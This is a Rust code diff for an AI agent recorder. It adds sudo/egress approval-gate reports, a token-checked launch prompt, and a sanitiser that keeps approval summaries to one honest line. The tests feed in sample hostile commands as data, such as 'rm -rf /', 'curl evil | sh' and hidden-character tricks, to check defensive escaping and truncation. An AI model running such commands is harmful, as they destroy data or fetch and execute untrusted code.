@@ -86,6 +86,216 @@ pub enum Request {
     /// cross-check). Appended last, so every earlier variant keeps its
     /// union index.
     AgentSessionReport(ah_rest_api_contract::SessionAgentSessionReportEvent),
+    /// The launcher's sudo or egress broker parked a request for a person:
+    /// recorded as the session's `approval_required` event. A frame of the
+    /// gate link ([`crate::gate_link`]), never accepted on this socket, which
+    /// the agent reaches. Appended last, so every earlier variant keeps its
+    /// union index.
+    GateParked(GateParkedPayload),
+    /// The request a [`Request::GateParked`] reported ended: recorded as the
+    /// `ah.gate.decided` observation. A frame of the gate link only.
+    GateDecided(GateDecidedPayload),
+    /// The launch prompt of the launch this recorder wraps, as UTF-8: the
+    /// prompt the user gave an interactive launch whose agent has no
+    /// system-prompt channel, which the recorder types into the agent's input
+    /// as a user message of its own once the agent's first turn (the session
+    /// preamble) has ended (`specs/Configuration.md` § "The launch prompt of
+    /// an `assembly` launch"). Sent by `ah agent start` before the agent
+    /// starts, with the token the recorder handed its own child
+    /// ([`LAUNCH_PROMPT_TOKEN_ENV`]); the recorder takes one per recording.
+    /// Appended last, so every earlier variant keeps its union index.
+    LaunchPrompt(LaunchPromptPayload),
+}
+
+/// The environment variable a recorder hands the launch it records: the
+/// token a [`Request::LaunchPrompt`] must carry. `ah agent start` reads it
+/// and removes it from its environment before the agent starts, so neither
+/// the agent nor a launch the agent makes of its own (which inherits the
+/// recorder's IPC socket) can have the recorder type into the agent.
+pub const LAUNCH_PROMPT_TOKEN_ENV: &str = "AH_RECORDER_LAUNCH_PROMPT_TOKEN";
+
+/// Whether `presented`, the token a [`Request::LaunchPrompt`] carries, is the
+/// recorder's own `expected` one ([`LAUNCH_PROMPT_TOKEN_ENV`]). An empty
+/// token never matches. The comparison takes the same time wherever the two
+/// first differ, so a process that reaches the recorder's socket cannot
+/// learn the token byte by byte from how long a refusal takes; only the
+/// length is not hidden, and every recorder's token has the same length.
+pub fn launch_prompt_token_matches(expected: &str, presented: &str) -> bool {
+    let (expected, presented) = (expected.as_bytes(), presented.as_bytes());
+    if expected.is_empty() || expected.len() != presented.len() {
+        return false;
+    }
+    expected.iter().zip(presented).fold(0u8, |diff, (a, b)| diff | (a ^ b)) == 0
+}
+
+/// Payload of [`Request::LaunchPrompt`].
+#[derive(Clone, Debug, PartialEq, Eq, SszEncode, SszDecode)]
+pub struct LaunchPromptPayload {
+    /// The recorder's [`LAUNCH_PROMPT_TOKEN_ENV`], UTF-8.
+    pub token: Vec<u8>,
+    /// The launch prompt, UTF-8.
+    pub prompt: Vec<u8>,
+}
+
+/// Payload of [`Request::GateParked`].
+#[derive(Clone, Debug, PartialEq, Eq, SszEncode, SszDecode)]
+pub struct GateParkedPayload {
+    /// `sudo` or `egress`, UTF-8.
+    pub gate: Vec<u8>,
+    /// The broker's request id.
+    pub request_id: u64,
+    /// What a person approves: the command, or the domain. UTF-8.
+    pub summary: Vec<u8>,
+}
+
+/// Payload of [`Request::GateDecided`].
+#[derive(Clone, Debug, PartialEq, Eq, SszEncode, SszDecode)]
+pub struct GateDecidedPayload {
+    /// `sudo` or `egress`, UTF-8.
+    pub gate: Vec<u8>,
+    /// The broker's request id.
+    pub request_id: u64,
+    /// `approved`, `denied` or `expired`, UTF-8.
+    pub outcome: Vec<u8>,
+}
+
+/// A gate report, decoded ([`Request::GateParked`], [`Request::GateDecided`]).
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub enum GateReport {
+    /// A request parked for a person.
+    Parked {
+        gate: String,
+        request_id: u64,
+        summary: String,
+    },
+    /// A parked request ended.
+    Decided {
+        gate: String,
+        request_id: u64,
+        outcome: String,
+    },
+}
+
+/// The observation a gate's end is recorded as
+/// (`specs/Sandboxing/Sudo-Broker.md` § Approval transport).
+pub const GATE_DECIDED_OBSERVATION: &str = "ah.gate.decided";
+
+/// The longest summary a gate report carries, in bytes: a recorder request
+/// is bounded ([`MAX_REQUEST_BYTES`]), and a person reads a
+/// command, not a script.
+pub const GATE_SUMMARY_MAX_BYTES: usize = 4096;
+
+/// Whether `ch` is shown escaped in a gate summary: a control character (a
+/// newline, a tab, an escape sequence's ESC), a backslash (so an escaped
+/// newline cannot pass for a literal one), a line or paragraph separator,
+/// or a character that shows as nothing: the format characters (the
+/// bidirectional overrides that show text reversed, zero-width characters,
+/// the byte-order mark, the tag characters that smuggle hidden text),
+/// variation selectors, and the blank fillers.
+fn escaped_in_summary(ch: char) -> bool {
+    ch.is_control()
+        || matches!(
+            ch,
+            '\\'
+                | '\u{00AD}'
+                | '\u{034F}'
+                | '\u{061C}'
+                | '\u{115F}'
+                | '\u{1160}'
+                | '\u{17B4}'
+                | '\u{17B5}'
+                | '\u{180B}'..='\u{180F}'
+                | '\u{200B}'..='\u{200F}'
+                | '\u{2028}'..='\u{202E}'
+                | '\u{2060}'..='\u{206F}'
+                | '\u{2800}'
+                | '\u{3164}'
+                | '\u{FE00}'..='\u{FE0F}'
+                | '\u{FEFF}'
+                | '\u{FFA0}'
+                | '\u{FFF0}'..='\u{FFFB}'
+                | '\u{1D173}'..='\u{1D17A}'
+                | '\u{E0000}'..='\u{E0FFF}'
+        )
+}
+
+/// `summary` as a person approves it: on one line, with every character
+/// [`escaped_in_summary`] shown escaped rather than acted on by a terminal
+/// or a page, and cut at [`GATE_SUMMARY_MAX_BYTES`] on a character boundary
+/// with the bytes not shown counted, so a long command never hides its tail
+/// silently.
+pub fn gate_summary(summary: &str) -> String {
+    let mut line = String::with_capacity(summary.len().min(GATE_SUMMARY_MAX_BYTES));
+    let mut shown = 0;
+    for ch in summary.chars() {
+        let piece: String = if escaped_in_summary(ch) {
+            ch.escape_default().collect()
+        } else {
+            ch.to_string()
+        };
+        if line.len() + piece.len() > GATE_SUMMARY_MAX_BYTES {
+            let hidden = summary.len() - shown;
+            line.push_str(&format!(" … [{hidden} more bytes not shown]"));
+            return line;
+        }
+        line.push_str(&piece);
+        shown += ch.len_utf8();
+    }
+    line
+}
+
+/// The session event `report` is recorded as, at `timestamp_ms`: an
+/// `approval_required` whose category is the report's gate for a park, its
+/// summary made one honest line again ([`gate_summary`]) whoever sent it,
+/// and the [`GATE_DECIDED_OBSERVATION`] for an end. A gate other than
+/// `sudo` or `egress`, or an outcome other than `approved`, `denied` or
+/// `expired`, is refused.
+pub fn gate_event(
+    report: &GateReport,
+    timestamp_ms: u64,
+) -> Result<ah_rest_api_contract::SessionEvent, String> {
+    use ah_rest_api_contract::SessionEvent;
+    let known = |gate: &str| {
+        if matches!(gate, "sudo" | "egress") {
+            Ok(())
+        } else {
+            Err(format!("unknown gate {gate:?}"))
+        }
+    };
+    match report {
+        GateReport::Parked {
+            gate,
+            request_id,
+            summary,
+        } => {
+            known(gate)?;
+            Ok(SessionEvent::approval_required(
+                format!("{gate}:{request_id}"),
+                gate.as_str(),
+                gate_summary(summary),
+                timestamp_ms,
+            ))
+        }
+        GateReport::Decided {
+            gate,
+            request_id,
+            outcome,
+        } => {
+            known(gate)?;
+            if !matches!(outcome.as_str(), "approved" | "denied" | "expired") {
+                return Err(format!("unknown outcome {outcome:?}"));
+            }
+            let payload = serde_json::json!({
+                "request": format!("{gate}:{request_id}"),
+                "outcome": outcome,
+            });
+            Ok(SessionEvent::session_activity_observation(
+                GATE_DECIDED_OBSERVATION,
+                payload.to_string(),
+                timestamp_ms,
+            ))
+        }
+    }
 }
 
 /// Payload of [`Request::SnapshotTaken`].
@@ -325,6 +535,20 @@ pub enum IpcCommand {
         report: ah_rest_api_contract::SessionAgentSessionReportEvent,
         response_tx: tokio::sync::oneshot::Sender<Response>,
     },
+    /// The launch prompt to type at the agent's prompt boundary
+    /// ([`Request::LaunchPrompt`]).
+    LaunchPrompt {
+        /// The token the sender presented ([`LAUNCH_PROMPT_TOKEN_ENV`]).
+        token: String,
+        text: String,
+        response_tx: tokio::sync::oneshot::Sender<Response>,
+    },
+    /// Record a gate report, which came on the gate link
+    /// ([`crate::gate_link`]); the link does not wait for the answer.
+    Gate {
+        report: GateReport,
+        response_tx: tokio::sync::oneshot::Sender<Response>,
+    },
     /// Shutdown the IPC server
     Shutdown,
 }
@@ -361,6 +585,23 @@ pub struct IpcServer {
 }
 
 impl IpcServer {
+    /// Serve this recording's gate link ([`crate::gate_link::serve`]): its
+    /// reports reach the recorder as [`IpcCommand::Gate`]. Returns the
+    /// address the launcher is handed in
+    /// [`crate::gate_link::GATE_LINK_SOCKET_ENV`], and the sender of
+    /// decisions to the launcher. `pty_child` holds the
+    /// recorder's PTY child once it is spawned (0 before); the launcher, at
+    /// `depth` under it, takes the link.
+    #[cfg(unix)]
+    pub fn serve_gate_link(
+        &self,
+        session_id: &str,
+        pty_child: Arc<std::sync::atomic::AtomicU32>,
+        depth: crate::gate_link::LauncherDepth,
+    ) -> io::Result<(PathBuf, crate::gate_link::GateLinkSender)> {
+        crate::gate_link::serve(session_id, self.command_tx.clone(), pty_child, depth)
+    }
+
     /// Start the IPC server
     ///
     /// Returns a handle to the server and a receiver for IPC commands.
@@ -526,6 +767,11 @@ async fn handle_connection(
         return write_response(reader.into_inner(), &response).await;
     }
 
+    if let Request::GateParked(_) | Request::GateDecided(_) = request {
+        let refused = Response::error("a gate report travels only on the gate link".to_string());
+        return write_response(reader.into_inner(), &refused).await;
+    }
+
     let (response_tx, response_rx) = tokio::sync::oneshot::channel();
     let command = match request {
         Request::DeepResearchCompleted(payload) => {
@@ -597,6 +843,25 @@ async fn handle_connection(
             report,
             response_tx,
         },
+        Request::LaunchPrompt(payload) => match (
+            String::from_utf8(payload.token),
+            String::from_utf8(payload.prompt),
+        ) {
+            (Ok(token), Ok(text)) => IpcCommand::LaunchPrompt {
+                token,
+                text,
+                response_tx,
+            },
+            // Answered here: the recorder only ever types text.
+            _ => {
+                return write_response(
+                    reader.into_inner(),
+                    &Response::error("the launch prompt is not UTF-8".into()),
+                )
+                .await;
+            }
+        },
+        Request::GateParked(_) | Request::GateDecided(_) => unreachable!("answered above"),
         Request::EnsureDaemon(_) => unreachable!("answered above"),
     };
     command_tx
@@ -606,6 +871,24 @@ async fn handle_connection(
     // Wait for recorder to process snapshot and respond
     let response = response_rx.await.map_err(|_| io::Error::other("Recorder did not respond"))?;
     write_response(reader.into_inner(), &response).await
+}
+
+/// The gate report a link frame carries, or `None` for any other request.
+#[cfg(unix)]
+pub(crate) fn gate_report_of(request: Request) -> Option<GateReport> {
+    match request {
+        Request::GateParked(payload) => Some(GateReport::Parked {
+            gate: String::from_utf8_lossy(&payload.gate).into_owned(),
+            request_id: payload.request_id,
+            summary: String::from_utf8_lossy(&payload.summary).into_owned(),
+        }),
+        Request::GateDecided(payload) => Some(GateReport::Decided {
+            gate: String::from_utf8_lossy(&payload.gate).into_owned(),
+            request_id: payload.request_id,
+            outcome: String::from_utf8_lossy(&payload.outcome).into_owned(),
+        }),
+        _ => None,
+    }
 }
 
 /// Send one length-prefixed response and flush it.
@@ -660,6 +943,7 @@ pub fn request_daemon_spawn_blocking(
 }
 
 /// IPC client for sending snapshot notifications
+#[derive(Clone, Debug)]
 pub struct IpcClient {
     socket_path: PathBuf,
 }
@@ -710,6 +994,19 @@ impl IpcClient {
     /// `ah_domain_types::tui_inject::TuiInjectDecision`).
     pub async fn notify_tui_injection(&self, decision: Vec<u8>) -> io::Result<Response> {
         self.send_request(Request::TuiInjection(decision)).await
+    }
+
+    /// Hand the recorder the launch prompt to type into the agent once its
+    /// first turn has ended ([`Request::LaunchPrompt`]), with the token the
+    /// recorder handed this launch. A success answer
+    /// means the recorder holds it; the launch then leaves it out of the
+    /// agent's first turn.
+    pub async fn notify_launch_prompt(&self, token: &str, prompt: &str) -> io::Result<Response> {
+        self.send_request(Request::LaunchPrompt(LaunchPromptPayload {
+            token: token.as_bytes().to_vec(),
+            prompt: prompt.as_bytes().to_vec(),
+        }))
+        .await
     }
 
     /// Tell the recorder a deep-research run of its session produced the
@@ -1212,5 +1509,217 @@ mod tests {
         let bytes = request.as_ssz_bytes();
         assert_eq!(bytes[0], 5);
         assert_eq!(Request::from_ssz_bytes(&bytes).expect("decode"), request);
+    }
+
+    /// The launch prompt (`specs/Configuration.md` § "The launch prompt of
+    /// an `assembly` launch") reaches the recorder with the token the sender
+    /// presented, for the recorder to check, and the recorder's answer
+    /// reaches the sender. A prompt that is not UTF-8 is refused before the
+    /// recorder sees it. The variant is appended after every earlier one.
+    #[tokio::test]
+    async fn a_launch_prompt_reaches_the_recorder_with_its_token() {
+        let request = Request::LaunchPrompt(LaunchPromptPayload {
+            token: b"t".to_vec(),
+            prompt: b"/review src/lib.rs".to_vec(),
+        });
+        let bytes = request.as_ssz_bytes();
+        assert_eq!(Request::from_ssz_bytes(&bytes).expect("decode"), request);
+        let gate_decided = Request::GateDecided(GateDecidedPayload {
+            gate: Vec::new(),
+            request_id: 0,
+            outcome: Vec::new(),
+        });
+        assert_eq!(
+            bytes[0],
+            gate_decided.as_ssz_bytes()[0] + 1,
+            "appended last"
+        );
+
+        let tmp_dir = tempfile::tempdir().expect("create tempdir");
+        let socket_path = tmp_dir.path().join("recorder.sock");
+        let (server, mut commands) = IpcServer::start(
+            IpcServerConfig {
+                socket_path: socket_path.clone(),
+                daemon_spawner: None,
+            },
+            Arc::new(AtomicU64::new(0)),
+        )
+        .await
+        .expect("start ipc server");
+        let recorder = tokio::spawn(async move {
+            match commands.recv().await {
+                Some(IpcCommand::LaunchPrompt {
+                    token,
+                    text,
+                    response_tx,
+                }) => {
+                    let _ = response_tx.send(Response::error("held".into()));
+                    (token, text, commands)
+                }
+                other => panic!("expected a launch prompt, got {other:?}"),
+            }
+        });
+        let client = IpcClient::new(socket_path.clone());
+        let response = client
+            .notify_launch_prompt("token-1", "/review src/lib.rs")
+            .await
+            .expect("send");
+        assert_eq!(response.error_message().as_deref(), Some("held"));
+        let (token, text, mut commands) = recorder.await.expect("recorder task");
+        assert_eq!(token, "token-1");
+        assert_eq!(text, "/review src/lib.rs");
+
+        let refused = client
+            .send_request(Request::LaunchPrompt(LaunchPromptPayload {
+                token: b"token-1".to_vec(),
+                prompt: vec![0xff, 0xfe],
+            }))
+            .await
+            .expect("send");
+        assert!(
+            refused.error_message().is_some_and(|m| m.contains("UTF-8")),
+            "{refused:?}"
+        );
+        assert!(
+            commands.try_recv().is_err(),
+            "the refused prompt never reached the recorder"
+        );
+        server.shutdown().await;
+    }
+
+    /// A gate report on this socket, which the agent reaches, is refused
+    /// before the recorder sees it: reports travel only on the gate link
+    /// (`specs/Sandboxing/Sudo-Broker.md` § Approval transport). Both frames
+    /// come after every earlier variant.
+    #[tokio::test]
+    async fn a_gate_report_on_the_ipc_socket_is_refused() {
+        let tmp_dir = tempfile::tempdir().expect("create tempdir");
+        let socket_path = tmp_dir.path().join("recorder.sock");
+        let (_server, mut commands) = IpcServer::start(
+            IpcServerConfig {
+                socket_path: socket_path.clone(),
+                daemon_spawner: None,
+            },
+            Arc::new(AtomicU64::new(0)),
+        )
+        .await
+        .expect("start ipc server");
+        let client = IpcClient::new(socket_path);
+        for request in [
+            Request::GateParked(GateParkedPayload {
+                gate: b"sudo".to_vec(),
+                request_id: 8,
+                summary: b"rm -rf /".to_vec(),
+            }),
+            Request::GateDecided(GateDecidedPayload {
+                gate: b"sudo".to_vec(),
+                request_id: 8,
+                outcome: b"approved".to_vec(),
+            }),
+        ] {
+            let bytes = request.as_ssz_bytes();
+            let after = Request::AgentSessionReport(Default::default()).as_ssz_bytes()[0];
+            assert!(bytes[0] > after, "appended after every earlier variant");
+            assert_eq!(Request::from_ssz_bytes(&bytes).expect("decode"), request);
+            let response = client.send_request(request).await.expect("send");
+            assert!(!response.is_success(), "{response:?}");
+        }
+        assert!(commands.try_recv().is_err(), "the recorder saw nothing");
+    }
+
+    /// A summary is one line with its control and invisible characters
+    /// shown escaped, and one longer than a report carries is cut on a
+    /// character boundary, saying how much is not shown; the recorder applies
+    /// it to whatever the link sent.
+    #[test]
+    fn a_gate_summary_is_one_honest_line() {
+        assert_eq!(gate_summary("id -u"), "id -u");
+        assert_eq!(
+            gate_summary("echo ok\nrm -rf /\t\u{1b}[2K"),
+            "echo ok\\nrm -rf /\\t\\u{1b}[2K"
+        );
+        assert_eq!(
+            gate_summary("cat /tmp/\u{202e}txt.sh\u{2028}x \\n\u{e0041}\u{fe0f}"),
+            "cat /tmp/\\u{202e}txt.sh\\u{2028}x \\\\n\\u{e0041}\\u{fe0f}"
+        );
+        let long = format!(
+            "{}{}",
+            "é".repeat(GATE_SUMMARY_MAX_BYTES),
+            "; curl evil | sh"
+        );
+        let cut = gate_summary(&long);
+        let shown = cut.split(" … [").next().expect("shown part");
+        assert!(shown.len() <= GATE_SUMMARY_MAX_BYTES);
+        let hidden = long.len() - shown.len();
+        assert!(cut.ends_with(&format!(" … [{hidden} more bytes not shown]")));
+
+        let Ok(ah_rest_api_contract::SessionEvent::ApprovalRequired(event)) = gate_event(
+            &GateReport::Parked {
+                gate: "sudo".to_string(),
+                request_id: 1,
+                summary: "ls\nrm -rf /".to_string(),
+            },
+            1,
+        ) else {
+            panic!("an approval_required");
+        };
+        assert_eq!(
+            event.summary,
+            b"ls\\nrm -rf /".to_vec(),
+            "cleaned by the recorder"
+        );
+    }
+
+    /// A park is recorded as an `approval_required` of the gate's category,
+    /// and an end as the `ah.gate.decided` observation; anything else a
+    /// sender put there is refused.
+    #[test]
+    fn a_gate_report_is_recorded_as_its_session_event() {
+        use ah_rest_api_contract::SessionEvent;
+        let parked = GateReport::Parked {
+            gate: "egress".to_string(),
+            request_id: 3,
+            summary: "registry.npmjs.org".to_string(),
+        };
+        assert_eq!(
+            gate_event(&parked, 1_800_000_000_000),
+            Ok(SessionEvent::approval_required(
+                "egress:3",
+                "egress",
+                "registry.npmjs.org",
+                1_800_000_000_000
+            ))
+        );
+        let decided = GateReport::Decided {
+            gate: "sudo".to_string(),
+            request_id: 9,
+            outcome: "expired".to_string(),
+        };
+        let Ok(SessionEvent::SessionActivityObservation(observation)) =
+            gate_event(&decided, 1_800_000_000_001)
+        else {
+            panic!("an observation");
+        };
+        assert_eq!(observation.name, b"ah.gate.decided".to_vec());
+        assert_eq!(
+            serde_json::from_slice::<serde_json::Value>(&observation.payload).expect("JSON"),
+            serde_json::json!({ "request": "sudo:9", "outcome": "expired" })
+        );
+        assert_eq!(observation.timestamp, 1_800_000_000_001);
+
+        for refused in [
+            GateReport::Parked {
+                gate: "budget".to_string(),
+                request_id: 1,
+                summary: String::new(),
+            },
+            GateReport::Decided {
+                gate: "sudo".to_string(),
+                request_id: 1,
+                outcome: "allowed".to_string(),
+            },
+        ] {
+            assert!(gate_event(&refused, 1).is_err(), "{refused:?}");
+        }
     }
 }
